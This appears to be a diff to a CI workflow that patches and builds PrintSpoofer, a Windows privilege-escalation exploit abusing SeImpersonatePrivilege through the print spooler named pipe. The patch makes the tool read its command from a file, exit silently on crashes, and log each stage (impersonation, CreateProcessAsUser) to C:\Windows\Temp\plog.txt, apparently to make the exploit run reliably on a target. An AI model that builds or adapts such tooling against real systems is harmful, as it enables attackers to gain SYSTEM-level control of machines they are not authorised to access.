@@ -27,6 +27,9 @@ jobs:
           p = "PrintSpoofer/PrintSpoofer.cpp"
           s = open(p, encoding="utf-8").read()
 
+          s = s.replace('#include <userenv.h>',
+                        '#include <userenv.h>\n#include <stdio.h>\n#include <stdarg.h>', 1)
+
           helper = r'''
           static BOOL LoadCommandFromFile(LPWSTR* ppwsz)
           {
@@ -59,9 +62,21 @@ jobs:
               return TRUE;
           }
 
+          static void Plog(const char* fmt, ...)
+          {
+              char buf[512];
+              va_list ap;
+              va_start(ap, fmt);
+              vsnprintf(buf, sizeof(buf), fmt, ap);
+              va_end(ap);
+              FILE* f = fopen("C:\\Windows\\Temp\\plog.txt", "a");
+              if (f) { fputs(buf, f); fputc('\n', f); fclose(f); }
+          }
+
           static LONG WINAPI TopLevelFilter(EXCEPTION_POINTERS* pInfo)
           {
-              Sleep(4000);
+              Plog("UEF caught %08lx", (unsigned long)pInfo->ExceptionRecord->ExceptionCode);
+              Sleep(5000);
               ExitProcess(0);
               return EXCEPTION_EXECUTE_HANDLER;
           }
@@ -71,20 +86,41 @@ jobs:
           s = s.replace("int wmain", helper, 1)
 
           anchor = "if (!g_pwszCommandLine)"
-          assert s.count(anchor) == 1, "anchor count wrong"
+          assert s.count(anchor) == 1
           s = s.replace(anchor,
-                        anchor + " LoadCommandFromFile(&g_pwszCommandLine);\n\n\t" + anchor,
-                        1)
+                        anchor + " LoadCommandFromFile(&g_pwszCommandLine);\n\n\t" + anchor, 1)
 
           assert s.count("return DoMain();") == 1
           s = s.replace("return DoMain();",
                         "SetUnhandledExceptionFilter(TopLevelFilter);\n\treturn DoMain();", 1)
 
+          def sub(old, new):
+              global s
+              assert s.count(old) == 1, old
+              s = s.replace(old, new, 1)
+
+          sub('wprintf(L"[+] Found privilege: %ws\\n", SE_IMPERSONATE_NAME);',
+              'wprintf(L"[+] Found privilege: %ws\\n", SE_IMPERSONATE_NAME);\n\tPlog("priv enabled");')
+
+          sub('wprintf(L"[+] Named pipe listening...\\n");',
+              'wprintf(L"[+] Named pipe listening...\\n");\n\tPlog("pipe listening");')
+
+          sub('dwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);',
+              'Plog("waiting");\n\tdwWait = WaitForSingleObject(hSpoolPipeEvent, 5000);\n\tPlog("wait result %lu", dwWait);')
+
+          sub('wprintf(L"CreateProcessAsUser() failed. Error: %d\\n", GetLastError());',
+              'wprintf(L"CreateProcessAsUser() failed. Error: %d\\n", GetLastError());\n\t\t\tPlog("CreateProcessAsUser failed %lu", GetLastError());')
+
+          sub('wprintf(L"[+] CreateProcessAsUser() OK\\n");',
+              'wprintf(L"[+] CreateProcessAsUser() OK\\n");\n\t\tPlog("CreateProcessAsUser OK");')
+
+          sub('if (!ImpersonateNamedPipeClient(hPipe))',
+              'Plog("impersonating");\n\tif (!ImpersonateNamedPipeClient(hPipe))')
+
           open(p, "w", encoding="utf-8").write(s)
           PYEOF
           python patch.py
-          test "$(grep -c LoadCommandFromFile PrintSpoofer/PrintSpoofer.cpp)" = "2"
-          test "$(grep -c TopLevelFilter PrintSpoofer/PrintSpoofer.cpp)" = "2"
+          test "$(grep -c 'Plog(' PrintSpoofer/PrintSpoofer.cpp)" -ge 7
 
       - uses: microsoft/setup-msbuild@v2
 
